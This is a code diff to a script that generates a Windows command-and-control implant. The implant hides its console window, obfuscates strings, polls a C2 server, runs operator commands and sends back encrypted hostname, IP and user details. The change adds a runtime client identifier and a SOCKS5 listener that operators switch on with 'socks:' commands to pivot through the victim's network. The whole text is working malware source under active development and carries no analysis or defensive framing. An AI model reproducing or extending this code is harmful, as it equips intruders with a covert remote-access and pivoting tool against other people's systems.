@@ -298,6 +298,7 @@ cat > beacon.c << EOF
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
+#include <ctype.h>
 #include <io.h>
 #include <process.h>
 #include <time.h>
@@ -530,6 +531,7 @@ unsigned char OBF_USER_AGENT[] = { $OBF_UA_BYTES, 0 };
 #define C2_URL "$URL"
 #define MALEABLE "$MALEABLE"
 #define CLIENT_ID "$CLIENT_ID"
+#define LCLIENT_ID L"$CLIENT_ID"
 #define SLEEP_BASE $SLEEP_BASE  // ms
 #define MIN_JITTER $MIN_JITTER    // $MIN_JITTER%
 #define MAX_JITTER $MAX_JITTER    // $MAX_JITTER%
@@ -542,6 +544,46 @@ unsigned char OBF_USER_AGENT[] = { $OBF_UA_BYTES, 0 };
 #define CONFIG_PATH L"/config.json"
 #define C2_PATH "$MALEABLE$CLIENT_ID"
 #define LC2_PATH L"$MALEABLE$CLIENT_ID"
+static char g_client_id[64] = CLIENT_ID;
+static char g_c2_path[128] = "$MALEABLE" CLIENT_ID;
+static WCHAR g_lc2_path[128] = L"$MALEABLE" LCLIENT_ID;
+
+static BOOL valid_runtime_client_id(const char* value) {
+    size_t length = value ? strlen(value) : 0;
+    if (length == 0 || length >= sizeof(g_client_id)) return FALSE;
+    if (!isalnum((unsigned char)value[0])) return FALSE;
+    for (size_t index = 0; index < length; index++) {
+        char ch = value[index];
+        if (!isalnum((unsigned char)ch) && ch != '_' && ch != '-') return FALSE;
+    }
+    return TRUE;
+}
+
+static void init_client_id(void) {
+    char candidate[64] = {0};
+    DWORD env_len = GetEnvironmentVariableA("LZ_CLIENT_ID", candidate, sizeof(candidate));
+    if (env_len == 0 || env_len >= sizeof(candidate)) {
+        candidate[0] = '\0';
+        char path[MAX_PATH] = {0};
+        if (GetModuleFileNameA(NULL, path, sizeof(path))) {
+            char* base = strrchr(path, '\\\\');
+            base = base ? base + 1 : path;
+            char* dot = strrchr(base, '.');
+            if (dot) *dot = '\0';
+            const char* suffix = strstr(base, "beacon_");
+            if (suffix) {
+                strncpy(candidate, suffix, sizeof(candidate) - 1);
+                candidate[sizeof(candidate) - 1] = '\0';
+            }
+        }
+    }
+    if (valid_runtime_client_id(candidate)) {
+        strncpy(g_client_id, candidate, sizeof(g_client_id) - 1);
+        g_client_id[sizeof(g_client_id) - 1] = '\0';
+    }
+    snprintf(g_c2_path, sizeof(g_c2_path), "%s%s", MALEABLE, g_client_id);
+    MultiByteToWideChar(CP_ACP, 0, g_c2_path, -1, g_lc2_path, (int)(sizeof(g_lc2_path) / sizeof(WCHAR)));
+}
 #ifndef min
 #define min(a,b) (((a) < (b)) ? (a) : (b))
 #endif
@@ -643,6 +685,16 @@ typedef struct {
     int targetPort;
 } ProxyListener;
 
+typedef struct {
+    SOCKET listenSocket;
+    BOOL running;
+    int listenPort;
+} SocksListener;
+
+typedef struct {
+    SOCKET client;
+} SocksConn;
+
 
 LazyDataType lazyconf;
 
@@ -654,6 +706,9 @@ static int numProxySessions = 0;
 static ProxyListener proxyListeners[10];
 static int numProxyListeners = 0;
 static BOOL proxyInitialized = FALSE;
+
+static SocksListener socksListeners[10];
+static int numSocksListeners = 0;
 
 // === FIRMA DE SpLsaModeInitialize (MinGW compatible) ===
 
@@ -1206,6 +1261,8 @@ void cleanSystemLogs();
 void restartClient();
 void selfDestruct();
 BOOL startProxy(const char* listenAddr, const char* targetAddr);
+BOOL startSocks(int listenPort);
+BOOL stopSocks(int listenPort);
 void simulateLegitimateTraffic(void* param);
 void PortScanner(char* targetIP, int* ports, int numPorts);
 char* encrypt_data(const char* data);
@@ -2840,6 +2897,274 @@ void cleanupProxy() {
     LeaveCriticalSection(&proxyMutex);
     DeleteCriticalSection(&proxyMutex);
     proxyInitialized = FALSE;
+}
+
+// Minimal SOCKS5 (CONNECT) listener for operator-side pivoting.
+static BOOL socks_read_full(SOCKET sock, unsigned char* buffer, int length) {
+    int received = 0;
+    while (received < length) {
+        int chunk = recv(sock, (char*)buffer + received, length - received, 0);
+        if (chunk <= 0) {
+            return FALSE;
+        }
+        received += chunk;
+    }
+    return TRUE;
+}
+
+static BOOL socks_write_full(SOCKET sock, const unsigned char* buffer, int length) {
+    int sent = 0;
+    while (sent < length) {
+        int chunk = send(sock, (const char*)buffer + sent, length - sent, 0);
+        if (chunk <= 0) {
+            return FALSE;
+        }
+        sent += chunk;
+    }
+    return TRUE;
+}
+
+static void socks_relay_pair(SOCKET client, SOCKET server) {
+    SOCKET* relay1 = (SOCKET*)malloc(2 * sizeof(SOCKET));
+    SOCKET* relay2 = (SOCKET*)malloc(2 * sizeof(SOCKET));
+    if (!relay1 || !relay2) {
+        free(relay1);
+        free(relay2);
+        return;
+    }
+    relay1[0] = client;
+    relay1[1] = server;
+    relay2[0] = server;
+    relay2[1] = client;
+    HANDLE thread1 = (HANDLE)_beginthread(relay_thread, 0, relay1);
+    HANDLE thread2 = (HANDLE)_beginthread(relay_thread, 0, relay2);
+    HANDLE threads[2] = { thread1, thread2 };
+    WaitForMultipleObjects(2, threads, FALSE, INFINITE);
+}
+
+void WINAPI socks_client_thread(void* param) {
+    SocksConn* conn = (SocksConn*)param;
+    SOCKET client = conn ? conn->client : INVALID_SOCKET;
+    if (conn) {
+        free(conn);
+    }
+    if (client == INVALID_SOCKET) {
+        _endthread();
+        return;
+    }
+
+    unsigned char greeting[2];
+    if (!socks_read_full(client, greeting, 2) || greeting[0] != 0x05) {
+        closesocket(client);
+        _endthread();
+        return;
+    }
+    int nmethods = greeting[1];
+    unsigned char methods[255];
+    if (nmethods > 0 && !socks_read_full(client, methods, nmethods)) {
+        closesocket(client);
+        _endthread();
+        return;
+    }
+    unsigned char method_reply[2] = { 0x05, 0x00 };
+    if (!socks_write_full(client, method_reply, 2)) {
+        closesocket(client);
+        _endthread();
+        return;
+    }
+
+    unsigned char header[4];
+    if (!socks_read_full(client, header, 4) || header[0] != 0x05) {
+        closesocket(client);
+        _endthread();
+        return;
+    }
+    if (header[1] != 0x01) {
+        unsigned char reject[10] = { 0x05, 0x07, 0x00, 0x01, 0, 0, 0, 0, 0, 0 };
+        socks_write_full(client, reject, 10);
+        closesocket(client);
+        _endthread();
+        return;
+    }
+
+    char target[256] = {0};
+    unsigned short target_port = 0;
+    if (header[3] == 0x01) {
+        unsigned char addr[4];
+        unsigned char port_bytes[2];
+        if (!socks_read_full(client, addr, 4) || !socks_read_full(client, port_bytes, 2)) {
+            closesocket(client);
+            _endthread();
+            return;
+        }
+        snprintf(target, sizeof(target), "%u.%u.%u.%u", addr[0], addr[1], addr[2], addr[3]);
+        target_port = (unsigned short)((port_bytes[0] << 8) | port_bytes[1]);
+    } else if (header[3] == 0x03) {
+        unsigned char name_len = 0;
+        if (!socks_read_full(client, &name_len, 1) || name_len == 0) {
+            closesocket(client);
+            _endthread();
+            return;
+        }
+        unsigned char name[255];
+        unsigned char port_bytes[2];
+        if (!socks_read_full(client, name, name_len) || !socks_read_full(client, port_bytes, 2)) {
+            closesocket(client);
+            _endthread();
+            return;
+        }
+        if (name_len >= sizeof(target)) {
+            name_len = sizeof(target) - 1;
+        }
+        memcpy(target, name, name_len);
+        target[name_len] = '\0';
+        target_port = (unsigned short)((port_bytes[0] << 8) | port_bytes[1]);
+    } else {
+        unsigned char reject[10] = { 0x05, 0x08, 0x00, 0x01, 0, 0, 0, 0, 0, 0 };
+        socks_write_full(client, reject, 10);
+        closesocket(client);
+        _endthread();
+        return;
+    }
+
+    struct hostent* host = gethostbyname(target);
+    if (!host || host->h_addrtype != AF_INET || !host->h_addr_list[0]) {
+        unsigned char fail[10] = { 0x05, 0x04, 0x00, 0x01, 0, 0, 0, 0, 0, 0 };
+        socks_write_full(client, fail, 10);
+        closesocket(client);
+        _endthread();
+        return;
+    }
+
+    SOCKET server = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+    if (server == INVALID_SOCKET) {
+        unsigned char fail[10] = { 0x05, 0x01, 0x00, 0x01, 0, 0, 0, 0, 0, 0 };
+        socks_write_full(client, fail, 10);
+        closesocket(client);
+        _endthread();
+        return;
+    }
+    struct sockaddr_in server_addr = {0};
+    server_addr.sin_family = AF_INET;
+    server_addr.sin_port = htons(target_port);
+    memcpy(&server_addr.sin_addr, host->h_addr_list[0], 4);
+    if (connect(server, (struct sockaddr*)&server_addr, sizeof(server_addr)) != 0) {
+        unsigned char fail[10] = { 0x05, 0x05, 0x00, 0x01, 0, 0, 0, 0, 0, 0 };
+        socks_write_full(client, fail, 10);
+        closesocket(server);
+        closesocket(client);
+        _endthread();
+        return;
+    }
+
+    unsigned char ok[10] = { 0x05, 0x00, 0x00, 0x01, 0, 0, 0, 0, 0, 0 };
+    if (!socks_write_full(client, ok, 10)) {
+        closesocket(server);
+        closesocket(client);
+        _endthread();
+        return;
+    }
+    printf("[+] SOCKS connect: %s:%u\n", target, (unsigned)target_port);
+    fflush(stdout);
+    socks_relay_pair(client, server);
+    closesocket(client);
+    closesocket(server);
+    _endthread();
+}
+
+void WINAPI socks_accept_thread(void* param) {
+    SocksListener* listener = (SocksListener*)param;
+    while (listener->running) {
+        struct sockaddr_in clientAddr;
+        int clientAddrLen = sizeof(clientAddr);
+        SOCKET client = accept(listener->listenSocket, (struct sockaddr*)&clientAddr, &clientAddrLen);
+        if (client == INVALID_SOCKET) {
+            if (listener->running) {
+                Sleep(100);
+            }
+            continue;
+        }
+        SocksConn* conn = (SocksConn*)malloc(sizeof(SocksConn));
+        if (!conn) {
+            closesocket(client);
+            continue;
+        }
+        conn->client = client;
+        _beginthread(socks_client_thread, 0, (void*)conn);
+    }
+    _endthread();
+}
+
+BOOL startSocks(int listenPort) {
+    if (listenPort <= 0 || listenPort > 65535) {
+        return FALSE;
+    }
+    initProxy();
+    EnterCriticalSection(&proxyMutex);
+    for (int i = 0; i < numSocksListeners; i++) {
+        if (socksListeners[i].running && socksListeners[i].listenPort == listenPort) {
+            LeaveCriticalSection(&proxyMutex);
+            return TRUE;
+        }
+    }
+    SocksListener* listener = NULL;
+    for (int i = 0; i < 10; i++) {
+        if (!socksListeners[i].running) {
+            listener = &socksListeners[i];
+            break;
+        }
+    }
+    LeaveCriticalSection(&proxyMutex);
+    if (!listener) {
+        return FALSE;
+    }
+
+    SOCKET listenSock = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+    if (listenSock == INVALID_SOCKET) {
+        return FALSE;
+    }
+    int opt = 1;
+    setsockopt(listenSock, SOL_SOCKET, SO_REUSEADDR, (char*)&opt, sizeof(opt));
+    struct sockaddr_in addr = {0};
+    addr.sin_family = AF_INET;
+    addr.sin_addr.s_addr = INADDR_ANY;
+    addr.sin_port = htons((unsigned short)listenPort);
+    if (bind(listenSock, (struct sockaddr*)&addr, sizeof(addr)) != 0 ||
+        listen(listenSock, 8) != 0) {
+        closesocket(listenSock);
+        return FALSE;
+    }
+    EnterCriticalSection(&proxyMutex);
+    listener->listenSocket = listenSock;
+    listener->listenPort = listenPort;
+    listener->running = TRUE;
+    if (numSocksListeners < 10) {
+        numSocksListeners++;
+    }
+    _beginthread(socks_accept_thread, 0, listener);
+    LeaveCriticalSection(&proxyMutex);
+    printf("[+] SOCKS5 listening on 0.0.0.0:%d\n", listenPort);
+    fflush(stdout);
+    return TRUE;
+}
+
+BOOL stopSocks(int listenPort) {
+    initProxy();
+    EnterCriticalSection(&proxyMutex);
+    BOOL found = FALSE;
+    for (int i = 0; i < numSocksListeners; i++) {
+        if (socksListeners[i].running && socksListeners[i].listenPort == listenPort) {
+            socksListeners[i].running = FALSE;
+            if (socksListeners[i].listenSocket != INVALID_SOCKET) {
+                closesocket(socksListeners[i].listenSocket);
+                socksListeners[i].listenSocket = INVALID_SOCKET;
+            }
+            found = TRUE;
+            break;
+        }
+    }
+    LeaveCriticalSection(&proxyMutex);
+    return found;
 }
 
 // Simplified function for directory compression
@@ -5008,7 +5333,7 @@ char* GetC2Command(const char* host, const char* path) {
     HINTERNET hRequest = WinHttpOpenRequest(
         hConnect,
         L"GET",
-        LC2_PATH,
+        g_lc2_path,
         NULL,
         WINHTTP_NO_REFERER,
         WINHTTP_DEFAULT_ACCEPT_TYPES,
@@ -5910,6 +6235,26 @@ void handleAdversary(char* command) {
         goto send_response;
     }
 
+    if (strncmp(command, "socks:", 6) == 0) {
+        int port = atoi(command + 6);
+        if (port > 0 && port <= 65535 && startSocks(port)) {
+            snprintf(output, sizeof(output), "SOCKS_READY %d", port);
+        } else {
+            snprintf(error, sizeof(error), "socks: failed to start on %d", port);
+        }
+        goto send_response;
+    }
+
+    if (strncmp(command, "stop_socks:", 11) == 0) {
+        int port = atoi(command + 11);
+        if (stopSocks(port)) {
+            snprintf(output, sizeof(output), "SOCKS_STOPPED %d", port);
+        } else {
+            snprintf(error, sizeof(error), "stop_socks: no listener on %d", port);
+        }
+        goto send_response;
+    }
+
     // --- Escaneo ---
     if (strncmp(command, "portscan:", 9) == 0) {
         char* target = command + 9;
@@ -6072,14 +6417,14 @@ send_response:
         goto send_response;
     }
 
-    cJSON_AddStringToObject(json_obj, "id", "windows" && strlen("windows") > 0 ? "windows" : "windows");
+    cJSON_AddStringToObject(json_obj, "id", g_client_id);
     cJSON_AddStringToObject(json_obj, "output", output && strlen(output) > 0 ? output : "Command executed with no output");
     cJSON_AddStringToObject(json_obj, "error", error ? error : "");
     cJSON_AddStringToObject(json_obj, "hostname", hostname ? hostname : "unknown");
     cJSON_AddStringToObject(json_obj, "ips", ips ? ips : "unknown");
     cJSON_AddStringToObject(json_obj, "user", user ? user : "unknown");
     cJSON_AddNumberToObject(json_obj, "pid", (double)GetCurrentProcessId());
-    cJSON_AddStringToObject(json_obj, "client", "windows");
+    cJSON_AddStringToObject(json_obj, "client", g_client_id);
     cJSON_AddStringToObject(json_obj, "command", command ? command : "unknown");
     cJSON_AddStringToObject(json_obj, "discovered_ips", discoveredLiveHosts ? discoveredLiveHosts : "");
     cJSON_AddStringToObject(json_obj, "result_portscan", portScanResults ? portScanResults : "");
@@ -6111,7 +6456,7 @@ send_response:
 
     
     char url[512];
-    snprintf(url, sizeof(url), "%s%s%s", C2_URL, MALEABLE, CLIENT_ID);
+    snprintf(url, sizeof(url), "%s%s%s", C2_URL, MALEABLE, g_client_id);
 
     char *encrypted = encrypt_data(json_str);
     if (encrypted) {
@@ -6140,6 +6485,9 @@ int main() {
     xor_string((char*)OBF_USER_AGENT, sizeof(OBF_USER_AGENT)-1, XOR_KEY);
     ShowWindow(GetConsoleWindow(), SW_HIDE);
     hex_to_bytes(aes_key_hex, aes_key, 32);
+    init_client_id();
+    printf("[D] runtime client id: %s (path: %s)\n", g_client_id, g_c2_path);
+    fflush(stdout);
     // Load configuration
     if (!load_lazyconf()) {
         printf("[-] Using fallback config (failed to reach C2 at %ls:%d)\n", LC2_HOST, C2_PORT);
@@ -6184,7 +6532,7 @@ int main() {
 
     // Bucle principal
     while (1) {
-        char* command = GetC2Command(C2_HOST, C2_PATH);
+        char* command = GetC2Command(C2_HOST, g_c2_path);
         if (command && strlen(command) > 0) {
             handleAdversary(command);
             free(command);
@@ -6691,6 +7039,7 @@ cat > implant_config_$CLIENT_ID.json << EOF
 {
     "id": "$ID",
     "name": "$CLIENT_ID",
+    "runtime_client_id": true,
     "binary": "$BINARY_PATH",
     "url_binary": "http://${C2_HOST}/${OUTPUT}",
     "os_id": "1",
